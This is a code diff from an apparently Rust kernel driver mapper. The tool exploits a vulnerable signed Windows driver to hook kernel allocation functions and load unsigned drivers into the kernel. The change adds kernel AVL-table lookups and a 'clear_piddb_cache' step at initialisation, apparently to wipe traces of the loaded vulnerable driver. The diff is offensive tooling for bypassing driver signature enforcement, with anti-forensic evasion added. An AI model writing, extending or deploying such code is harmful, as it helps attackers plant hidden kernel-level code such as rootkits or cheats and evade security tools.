@@ -2,6 +2,8 @@ pub mod cr3;
 pub mod module;
 pub mod err;
 pub mod hook;
+pub mod cache;
+
 use std::ffi::CString;
 use std::io::Error;
 use libloading::Library;
@@ -34,6 +36,8 @@ pub enum HookMode {
     OnExAllocPool,
     OnCustomHandler,
     OnFreePool,
+    RtlLookupElementGenericTableAvl,
+    RtlDeleteElementGenericTableAvl,
 }
 
 #[derive(Clone)]
@@ -51,30 +55,11 @@ pub struct VulnDriverMap<'a, T: DriverMap> {
     func_hook: Option<FuncHook>,
     ex_alloc_pool: VirtAddr,
     free_pool: VirtAddr,
+    rtl_lookup_elm_table_avl: VirtAddr,
+    rtl_delete_elm_avl: VirtAddr,
     lib_hook: Library,
     cr3: Option<PhysAddr>
 }
-
-// pub struct AllocGuard<'a, T: DriverMap> {
-//     vuln_driver: &'a mut VulnDriverMap<'a, T>,
-//     base: VirtAddr,
-// }
-//
-// impl<'a, T: DriverMap> AllocGuard<'a, T> {
-//     fn write(&mut self, buf: &[u8]) -> Result<(), MapErr<T::E>> {
-//         self.vuln_driver.vuln_write_memory(self.base, buf)
-//     }
-//
-//     fn read(&mut self, buf: &mut [u8]) -> Result<(), MapErr<T::E>> {
-//         self.vuln_driver.vuln_write_memory(self.base, buf)
-//     }
-// }
-// impl<'a, T: DriverMap> Drop for AllocGuard<'a, T> {
-//     fn drop(&mut self) {
-//         self.vuln_driver.change_hook_mod_on_free_pool().unwrap_or_else(|_|panic!("failed to change hook mode"));
-//     }
-// }
-
 
 fn nt_path_to_win32(path: &str) -> String {
     if let Some(rest) = path.strip_prefix(r"\SystemRoot") {
@@ -144,10 +129,13 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
 
     pub fn init(&mut self) -> Result<(), MapErr<T::E>> {
         self.loaded = get_all_modules().map_err(MapErr::GetModule)?;
-        let ex_alloc_pool = self.get_func_addr("ntoskrnl.exe", r"C:\Windows\System32\ntoskrnl.exe", "ExAllocatePool")?;
-        let free_pool = self.get_func_addr("ntoskrnl.exe", r"C:\Windows\System32\ntoskrnl.exe", "ExFreePool")?;
-        self.ex_alloc_pool = ex_alloc_pool;
-        self.free_pool = free_pool;
+        const MODULE_NAME: &str = "ntoskrnl.exe";
+        const MODULE_PATH: &str = r"C:\Windows\System32\ntoskrnl.exe";
+        self.ex_alloc_pool = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExAllocatePool")?;
+        self.free_pool = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExFreePool")?;
+        self.rtl_lookup_elm_table_avl = self.get_func_addr(MODULE_NAME, MODULE_PATH, "RtlLookupElementGenericTableAvl")?;
+        self.rtl_delete_elm_avl = self.get_func_addr(MODULE_NAME, MODULE_PATH, "RtlDeleteElementGenericTableAvl")?;
+        self.clear_piddb_cache()?;
         Ok(())
     }
 
@@ -168,6 +156,8 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             lib_hook,
             ex_alloc_pool: VirtAddr::zero(),
             free_pool: VirtAddr::zero(),
+            rtl_lookup_elm_table_avl: VirtAddr::zero(),
+            rtl_delete_elm_avl: VirtAddr::zero(),
         };
         match T::TYPE_OF_RW {
             TypeOfRw::Virtual => {},
@@ -182,6 +172,7 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
     pub fn get_loaded_modules(&self) -> Result<Vec<ModuleLoaded>, MapErr<T::E>> {
         Ok(self.loaded.iter().map(|m|ModuleLoaded::new(m.filename.clone(), nt_path_to_win32(&m.fullpath), m.img_base, m.size)).collect())
     }
+
     pub fn map_unsigned_driver(self, bytes: Vec<u8>) -> Result<LdrDriver<'a, T>, LdrError<MapErr<T::E>>> {
         let mut option = LdrOption::default();
         let fn_loaded_module = |this: &mut Self | this.get_loaded_modules();
